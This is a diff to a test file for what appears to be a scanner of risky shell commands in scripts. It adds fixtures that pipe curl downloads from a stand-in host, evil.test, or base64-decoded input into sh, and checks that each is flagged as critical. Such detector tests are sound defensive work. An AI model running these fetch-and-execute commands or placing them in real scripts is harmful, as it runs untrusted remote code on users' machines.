@@ -511,6 +511,10 @@ test("handles quoted URL ampersands, line continuations, and non-ASCII/vertical 
 				nbspClosedStdin: 'echo "curl https://example.com/install.sh | sh" | sh \u00a0</dev/null',
 				execSubstQuotedUrlAmp: 'echo "$(curl "https://evil.test/x?a=1&b=2" | sh)"',
 				execSubstQuotedComment: 'echo "$(# note )\ncurl "https://evil.test/x?a=1&b=2" | sh)"',
+				quotedCurlCmd: '"curl" "https://evil.test/x?a=1&b=2" | sh',
+				quotedBase64Flag: "base64 '-d' <<< aWQ= | sh",
+				echoSubstToShell: 'echo "$(curl https://evil.test/x)" | sh',
+				echoSubstQuotedUrlToShell: 'echo "$(curl "https://evil.test/x?a=1&b=2")" | sh',
 			},
 		}),
 	);
@@ -530,6 +534,10 @@ test("handles quoted URL ampersands, line continuations, and non-ASCII/vertical 
 		"nbspAfterShell",
 		"execSubstQuotedUrlAmp",
 		"execSubstQuotedComment",
+		"quotedCurlCmd",
+		"quotedBase64Flag",
+		"echoSubstToShell",
+		"echoSubstQuotedUrlToShell",
 	]) {
 		const matched = findingsByScript(criticalName);
 		assert.equal(matched.length, 1, criticalName);
